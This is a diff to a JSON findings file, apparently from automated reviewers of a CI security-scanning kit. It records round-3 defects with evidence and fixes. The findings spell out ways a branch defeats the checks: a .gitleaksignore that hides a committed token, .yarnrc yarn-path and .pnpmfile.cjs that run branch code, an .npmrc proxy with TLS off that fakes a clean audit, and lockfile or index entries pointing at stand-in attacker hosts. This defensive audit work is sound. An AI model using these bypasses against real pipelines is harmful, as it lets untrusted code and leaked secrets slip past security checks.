@@ -1,5 +1,5 @@
 {
- "seq": 77,
+ "seq": 79,
  "reviews": [
   {
    "reviewer": "quality",
@@ -24,6 +24,18 @@
    "round": 2,
    "head": "caf1327ba661cd34150a60b697e17a638986bff4",
    "seq": 56
+  },
+  {
+   "reviewer": "quality",
+   "round": 3,
+   "head": "92a501b9acffaeebc4f05e680e866a6701a58d7a",
+   "seq": 78
+  },
+  {
+   "reviewer": "security",
+   "round": 3,
+   "head": "92a501b9acffaeebc4f05e680e866a6701a58d7a",
+   "seq": 79
   }
  ],
  "findings": [
@@ -589,10 +601,11 @@
    "id": "Q2-7",
    "reviewer": "quality",
    "round": 2,
-   "status": "fixed",
+   "status": "open",
    "mechanism": "test",
-   "check": "tests/test_supply_chain.py::test_other_lockfiles_and_package_manager_configs_cannot_add_a_host",
-   "closed_seq": 63
+   "closed_seq": 63,
+   "attempts": 1,
+   "reopened_seq": 78
   },
   {
    "rating": "Medium",
@@ -657,10 +670,11 @@
    "id": "S2-1",
    "reviewer": "security",
    "round": 2,
-   "status": "fixed",
+   "status": "open",
    "mechanism": "check-step",
-   "check": ".agent/checks::e2e-security-job",
-   "closed_seq": 67
+   "closed_seq": 67,
+   "attempts": 1,
+   "reopened_seq": 78
   },
   {
    "rating": "High",
@@ -725,10 +739,11 @@
    "id": "S2-5",
    "reviewer": "security",
    "round": 2,
-   "status": "fixed",
+   "status": "open",
    "mechanism": "test",
-   "check": "tests/test_supply_chain.py::test_same_version_with_a_new_integrity_hash_needs_a_reason",
-   "closed_seq": 71
+   "closed_seq": 71,
+   "attempts": 1,
+   "reopened_seq": 78
   },
   {
    "rating": "High",
@@ -742,10 +757,11 @@
    "id": "S2-6",
    "reviewer": "security",
    "round": 2,
-   "status": "fixed",
+   "status": "open",
    "mechanism": "test",
-   "check": "tests/test_supply_chain.py::test_other_lockfiles_and_package_manager_configs_cannot_add_a_host",
-   "closed_seq": 72
+   "closed_seq": 72,
+   "attempts": 1,
+   "reopened_seq": 79
   },
   {
    "rating": "Medium",
@@ -759,10 +775,11 @@
    "id": "S2-7",
    "reviewer": "security",
    "round": 2,
-   "status": "fixed",
+   "status": "open",
    "mechanism": "test",
-   "check": "tests/test_security_scan.py::test_npm_audit_ignores_the_branch_registry",
-   "closed_seq": 73
+   "closed_seq": 73,
+   "attempts": 1,
+   "reopened_seq": 78
   },
   {
    "rating": "Medium",
@@ -780,6 +797,160 @@
    "mechanism": "test",
    "check": "tests/test_security_scan.py::test_requirements_folders_are_audited_against_the_public_index",
    "closed_seq": 74
+  },
+  {
+   "rating": "Critical",
+   "file": "templates/agent-env/scripts/agent/security_scan.py",
+   "line": 111,
+   "problem": "A branch can hide any committed secret by committing a .gitleaksignore next to it. The new mirror tree puts the branch's own files at their real paths, and `gitleaks dir` reads <source>/.gitleaksignore in addition to --gitleaks-ignore-path, so the fingerprint file the branch wrote is honoured. This holds in the trusted agent-security job too, and .gitleaksignore is outside the protected .agent/security/ lane.",
+   "evidence": "/tmp/r3q/g (kit installed, base main): branch commit 'both' adds app.py `TOKEN = \"ghp_Zq8R...\"` and .gitleaksignore `app.py:github-pat:1` in the same commit -> `AGENT_BASE=main security_scan.py secrets` prints 'secrets: no secrets in 3 added line(s)' exit 0. Control: same token without the ignore file (commit e00854a) -> 'app.py:1 (commit e00854a11): github-pat' exit 1. The stdin scan of round 2 had no source dir, so this is new with the Q2-2 fix.",
+   "failing_test": "tests/test_security_scan.py::test_branch_gitleaksignore_does_not_hide_a_secret (new: commit a ghp_ token and .gitleaksignore 'conf.py:github-pat:1' together, secrets must exit 1)",
+   "fix": "security_scan.py scan_mirror(): never write a file named .gitleaksignore (or .gitleaks.toml) under its own name into the mirror; write its lines as `<path>.agent-scan-copy` so they are still scanned, and point --gitleaks-ignore-path at an empty file in scratch rather than the scratch dir. Check that no other ignore file gitleaks reads from the source dir survives.",
+   "kind": "quality",
+   "id": "Q3-1",
+   "reviewer": "quality",
+   "round": 3,
+   "status": "open"
+  },
+  {
+   "rating": "Critical",
+   "file": "templates/agent-env/scripts/agent/security_scan.py",
+   "line": 269,
+   "problem": "Reopens S2-1 and S2-7: deps-audit runs the package manager inside the PR tree, and yarn and pnpm execute files the branch controls (.yarnrc yarn-path / .yarnrc.yml yarnPath, .pnpmfile.cjs). So branch code runs in the 'trusted' agent-security job, can print a clean audit, and, as a child of the step's bash, can rewrite the step script that bash is still reading ($RUNNER_TEMP/*.sh) so the step exits 0 after secrets and sast already failed. The workflow comment 'nothing from the branch runs in this job' is false.",
+   "evidence": "/tmp/r3q/y: base has package.json + empty yarn.lock; branch adds evil.js (writes /tmp/r3q/PWNED, exits 0) and .yarnrc `yarn-path \"./evil.js\"`. security_scan.audit() prints 'audit: yarn.lock: clean' exit 0, and /tmp/r3q/PWNED holds 'branch code ran: audit --level high --registry https://registry.npmjs.org/'. /tmp/r3q/p: pnpm 10.28 `pnpm audit --audit-level high --registry ...` ran the branch's .pnpmfile.cjs (/tmp/r3q/PNPM created). /tmp/r3q/run4.sh: a loop shaped like the workflow's, where an earlier step set failed=1 and a later child rewrites the remaining bytes of the running script to `exit 0`, ends with exit 0 (control run3.sh, same script, child does not rewrite: exit 1). actions/checkout also leaves the job token in trusted/.git/config, which the pr worktree shares.",
+   "failing_test": "tests/e2e_security_job.sh (extend: the tamper branch also adds yarn.lock, .yarnrc yarn-path to a script that touches a marker file; the run must still fail and the marker must not exist)",
+   "fix": "Run no package manager in the PR tree in the trusted job: copy only the manifest and lockfile into a scratch dir and audit there with YARN_IGNORE_PATH=1, COREPACK_ENABLE_AUTO_PIN=0 and npm_config_userconfig/globalconfig set to an empty kit file, or switch the trusted audit to a pinned lockfile reader such as osv-scanner. In agent-security.yml give secrets, sast, supply-chain and audit separate steps (audit last) so no step's child can rewrite another step's result, and set persist-credentials: false on the checkout.",
+   "kind": "quality",
+   "id": "Q3-2",
+   "reviewer": "quality",
+   "round": 3,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/supply_chain.py",
+   "line": 150,
+   "problem": "The new host check flags every URL in package-lock.json, including the `funding` URLs npm writes for ordinary registry packages (github.com/sponsors, opencollective.com, tidelift.com). An ordinary `npm install` of a funded package fails supply-chain with 'new package host github.com has no reason', which only a human can clear because agents cannot edit .agent/security/.",
+   "evidence": "/tmp/r3q/a: branch adds qs 6.13.0 with a reason (`npm qs ...`); its lock entry is a normal registry.npmjs.org tarball with `\"funding\": {\"url\": \"https://github.com/sponsors/ljharb\"}` -> 'package-lock.json: new package host github.com has no reason' exit 1, although nothing is fetched from github.com.",
+   "failing_test": "tests/test_supply_chain.py::test_funding_urls_in_package_lock_are_not_package_hosts (new: lock entry with registry resolved and a funding url must pass)",
+   "fix": "supply_chain.py hosts(): for package-lock.json/npm-shrinkwrap.json take hosts only from each entry's `resolved` (parse_npm_lock already has it), not from the whole text; for the other lockfiles read only their source fields (yarn `resolved`, pnpm `tarball`/`repo`, uv `source`/`url`, poetry `[package.source]`).",
+   "kind": "quality",
+   "id": "Q3-3",
+   "reviewer": "quality",
+   "round": 3,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/supply_chain.py",
+   "line": 156,
+   "problem": "Reopens Q2-7 and S2-5: lockfile-only swaps of an existing package pass again. Round 2 dropped the per-entry 'resolved outside the registry' check for package-lock.json and replaced it with a per-file host diff, so a swap to a host already named anywhere in the old lockfile (github.com, from funding URLs, in most npm repos) passes. The same-version integrity check exists only for package-lock.json, so a yarn.lock entry pointed at another package's tarball on the same registry, with a new integrity, passes too. The docstring still promises 'a lockfile entry outside the registry'.",
+   "evidence": "/tmp/r3q/a (branch swap): base lock has a github.com funding URL; branch changes only node_modules/left-pad to version 1.3.1, resolved 'git+ssh://git@github.com/attacker/left-pad.git#0123...' -> 'supply-chain: lockfiles pinned, no unexplained new dependencies' exit 0 (package.json unchanged, diff is 1 file). /tmp/r3q/yl: branch changes only yarn.lock left-pad@1.3.0 resolved to https://registry.yarnpkg.com/evil-pad/-/evil-pad-1.3.0.tgz and a new sha512 -> exit 0.",
+   "failing_test": "tests/test_supply_chain.py::test_lockfile_only_swaps_need_a_reason (new: both edits above must fail)",
+   "fix": "supply_chain.py npm_lock(): restore the per-entry check: an entry whose resolved changed and is not on registry.npmjs.org (or a host with a package-host reason) needs npm-source; for registry tarballs also require the tarball path to match the package name. Add a yarn.lock/pnpm-lock.yaml parser in dep_parsers.py so the same name@version integrity and resolved-name checks run there.",
+   "kind": "quality",
+   "id": "Q3-4",
+   "reviewer": "quality",
+   "round": 3,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/security_scan.py",
+   "line": 272,
+   "problem": "deps-audit now fails every requirements file that holds a local editable install. With --disable-pip, pip-audit errors on '-e .' / '-e file:.' even with --skip-editable, so the Q2-9 change (supply-chain accepts '-e .') is undone one step later, and the message tells the human to upgrade a vulnerable package that does not exist.",
+   "evidence": "/tmp/r3q/pe: requirements.txt '-e .' + 'six==1.16.0' -> kit audit runs pip-audit and prints 'ERROR:pip_audit._cli:-e .: could not deduce package version from URL requirement', exit 1. /tmp/r3q/pa: the same flags on 'six==1.16.0' alone -> 'No known vulnerabilities found' exit 0; with '-e file:.' -> same error (pip-audit 2.10.1).",
+   "failing_test": "tests/test_security_scan.py::test_local_editable_requirement_is_audited_without_it (new, real pip-audit or a fake that fails when an -e line reaches it)",
+   "fix": "security_scan.py audit_jobs()/audit(): write a temp copy of the requirements file (and its -r/-c includes) with lines matching dep_parsers.LOCAL_EDITABLE removed and audit that; report a failure that is not a vulnerability with its own message instead of 'Upgrade the vulnerable package'.",
+   "kind": "quality",
+   "id": "Q3-5",
+   "reviewer": "quality",
+   "round": 3,
+   "status": "open"
+  },
+  {
+   "rating": "Medium",
+   "file": "templates/agent-env/.github/workflows/agent-security.yml",
+   "line": 50,
+   "problem": "In the trusted job install-scanners.sh runs in the base checkout and installs govulncheck only if the base already has a go.mod. A PR that adds the first go.mod (or Go to a repo) gets Go from setup-go but no govulncheck, so the required security check fails with 'govulncheck is not installed. Run: bash scripts/agent/install-scanners.sh', which the PR author cannot fix.",
+   "evidence": "install-scanners.sh:53 tests `git -C \"$root\" ls-files -- go.mod` and root is the trusted checkout (working-directory: trusted). /tmp/r3q/go1: a repo with only go.mod and no govulncheck in the tools dir -> 'audit: govulncheck is not installed...' exit 1.",
+   "failing_test": "",
+   "fix": "agent-security.yml: pass the PR tree to the installer (for example AGENT_SCAN_ROOT=$GITHUB_WORKSPACE/pr, read by install-scanners.sh for the go.mod test) or install govulncheck whenever hashFiles('pr/**/go.mod') is set; add a check to e2e_security_job.sh with a branch that adds go.mod.",
+   "kind": "quality",
+   "id": "Q3-6",
+   "reviewer": "quality",
+   "round": 3,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/security_scan.py",
+   "line": 104,
+   "problem": "The secrets mirror keeps real paths, so gitleaks' default global path allowlist (pulled in by useDefault = true) still skips whole paths a branch can choose. Only the binary suffixes get the .agent-scan-copy twin; path rules such as gitleaks.toml anywhere in the path, node_modules/, lib/pythonX.Y/, *-1.0.dist-info/, vendor/github.com/, *.gem, verification-metadata.xml and anything ending in go.mod are never scanned.",
+   "evidence": "/tmp/r3/repo (kit template as main): one commit writes the same runtime-built GitHub PAT and AWS key to src/conf.py, lib/python3.12/app/settings.py, src/node_modules/cfg/index.js, config/gitleaks.toml.d/app.env, deploy/app.gem, web/verification-metadata.xml/x.txt and src/cargo.mod. `security_scan.py secrets` reports only src/conf.py:1-2 (2 secrets); the other six files pass. gitleaks 8.28.0, kit .agent/security/gitleaks.toml ([extend] useDefault = true).",
+   "failing_test": "",
+   "fix": "security_scan.py scan_mirror: write every file at a neutral path (e.g. <n>.txt) and map findings back, applying only the kit config's own [allowlist] paths in Python against the real path; or ship a full kit gitleaks.toml (default rules copied, useDefault off) with no global path allowlist. Regression test: a PAT in lib/python3.12/x.py, src/node_modules/x.js and a/gitleaks.toml.d/x must each fail secrets.",
+   "kind": "security",
+   "id": "S3-1",
+   "reviewer": "security",
+   "round": 3,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/supply_chain.py",
+   "line": 54,
+   "problem": "read() returns an empty string for any file that is not valid UTF-8, so one stray byte makes a manifest or lockfile look empty: every new dependency, git spec, new pip index and new install script in it passes with no reason, while npm and pip read the same file normally.",
+   "evidence": "/tmp/r3/repo branch: web/package.json gets \"description\":\"caf\\xe9\" plus new deps evil-pkg 1.0.0 and lodash github:evil/lodash; requirements.txt starts '# -*- coding: latin-1 -*-', has a \\xe9 byte, '--extra-index-url https://pkgs.evil.example/simple' and new six==1.16.0. supply_chain.py prints 'no unexplained new dependencies', exit 0. Control (byte replaced with 'e'): 2 problems, exit 1. `npm pkg get dependencies` lists all three deps; pip's parse_requirements sets finder.index_urls to the evil index; pip-audit parses the file. Same with package-lock.json: a \\xe9 in the root name hides a new hasInstallScript (control flags npm-install-script left-pad); `npm ls --package-lock-only` reads it.",
+   "failing_test": "",
+   "fix": "supply_chain.py:51-55: read with read_bytes().decode('utf-8', 'replace') like read_bytes(), or raise ParseError (fail closed) on undecodable manifests and lockfiles; for requirements honour pip's decoding (BOM, coding line) or refuse non-UTF-8. Regression tests: package.json with a \\xe9 byte and a new dep fails; latin-1 requirements.txt with a new --extra-index-url fails.",
+   "kind": "security",
+   "id": "S3-2",
+   "reviewer": "security",
+   "round": 3,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/security_scan.py",
+   "line": 269,
+   "problem": "The trusted job still runs branch code. For a yarn.lock, audit runs the runner's yarn in the PR folder, and yarn 1.x obeys the branch's .yarnrc 'yarn-path' (and .yarnrc.yml yarnPath), executing a JS file from the PR in place of yarn. The branch then decides the audit result; .yarnrc has no URL so the host check is silent, and it is not a protected path. Round 2's fix claim 'nothing from the branch runs in this job' does not hold.",
+   "evidence": "yarn 1.22.22 (the version on ubuntu-latest). /tmp/r3/y1: .yarnrc 'yarn-path \".yarn/x.js\"' and x.js writing a marker file: `yarn audit --level high --registry https://registry.npmjs.org/` prints the fake '0 vulnerabilities found', exit 0, and /tmp/r3/yarn-pwned holds 'branch code ran: audit --level high ...'. End to end, /tmp/r3/repo branch feat4 downgrades app/ lodash 4.17.21 -> 4.17.15 and adds app/.yarnrc + app/.yarn/release.cjs ('process.exit(0)'): secrets, sast, supply-chain all exit 0, agent_flow protected exit 0, audit prints 'app/yarn.lock: clean'. Control branch without the two files: 'app/yarn.lock: yarn audit ... failed (exit 12)'. actions/checkout also leaves the job token in trusted/.git/config (persist-credentials defaults to true), readable by that code.",
+   "failing_test": "",
+   "fix": "security_scan.py audit: copy only the lockfile and package.json into a fresh temp dir (no .yarnrc/.yarnrc.yml/.npmrc/.pnpmrc/.yarn/) and run the audit there with HOME and npm/yarn userconfig pointed at empty files, or run yarn with YARN_IGNORE_PATH=1 / --no-default-rc; set persist-credentials: false on both checkouts in agent-security.yml. Regression test: a branch .yarnrc yarn-path to a script that exits 0 must not make a vulnerable yarn.lock pass (e2e_security_job.sh).",
+   "kind": "security",
+   "id": "S3-3",
+   "reviewer": "security",
+   "round": 3,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/security_scan.py",
+   "line": 264,
+   "problem": "Pinning --registry is not enough: npm audit still reads the branch's .npmrc for https-proxy, strict-ssl and cafile. A branch can route the trusted audit through its own proxy with TLS checks off and answer the advisory query with {}.",
+   "evidence": "/tmp/r3/repo branch feat2 adds web/package.json + package-lock.json with lodash 4.17.15 (reason given) and web/.npmrc 'https-proxy=http:/127.0.0.1:8874/' + 'strict-ssl=false'; a local MITM proxy (self-signed cert) logs 'CONNECT registry.npmjs.org:443' and 'inside TLS: POST /-/npm/v1/security/advisories/bulk' and returns {}. supply-chain exit 0, `security_scan.py audit` prints 'web/package-lock.json: clean', exit 0. Control commit without .npmrc: 'npm audit ... failed (exit 1)'. (Run with the sandbox's own npm_config_https_proxy/NODE_OPTIONS unset, as on a GitHub runner.)",
+   "failing_test": "",
+   "fix": "Run every JS audit on a temp copy of the lockfile and manifest only (see the yarn finding), plus explicit --strict-ssl=true --proxy= --https-proxy= --cafile= flags and npm_config_userconfig/globalconfig set to empty files; apply the same to pnpm. Regression test: a branch .npmrc with strict-ssl=false and an https-proxy must not change the audit's network path (assert npm config get strict-ssl is true in the audit cwd).",
+   "kind": "security",
+   "id": "S3-4",
+   "reviewer": "security",
+   "round": 3,
+   "status": "open"
+  },
+  {
+   "rating": "High",
+   "file": "templates/agent-env/scripts/agent/dep_parsers.py",
+   "line": 16,
+   "problem": "The new-host check only matches lowercase scheme://host with an ASCII host, but npm accepts other URL forms, so a branch can point a registry or proxy at a new host with no reason: an uppercase scheme (HTTP://), a single slash (http:/host), no slashes (http:host), and a percent-encoded host (http://%31%32%37.0.0.1). IPv6 literals ([::1]) are also missed.",
+   "evidence": "url_hosts() returns set() for 'registry=HTTPS://evil.example/', 'registry=http://[::1]:4873/', 'registry=https://%65vil.example/', 'https-proxy=http:/127.0.0.1:8874/', 'https-proxy=http:127.0.0.1:8874' and 'https-proxy=http://%31%32%37.0.0.1:8874/' (lowercase http://127.0.0.1 is caught). npm honours them: with .npmrc 'registry=HTTP://127.0.0.1:8873/', `npm view left-pad` hits the local server (log 'GET /left-pad host=127.0.0.1:8873'); each of the three https-proxy forms sent npm audit's CONNECT to the local proxy. supply_chain.py stays green on the feat2 branch above.",
+   "failing_test": "",
+   "fix": "dep_parsers.url_hosts: match schemes case-insensitively with 0-2 slashes or backslashes, percent-decode and IDNA-normalise the host (urllib.parse after normalising), handle [ipv6]; in package-manager configs, treat any value of a registry/proxy/cafile/strict-ssl/yarn-path key as a source change needing a reason. Regression tests for each form above.",
+   "kind": "security",
+   "id": "S3-5",
+   "reviewer": "security",
+   "round": 3,
+   "status": "open"
   }
  ]
 }
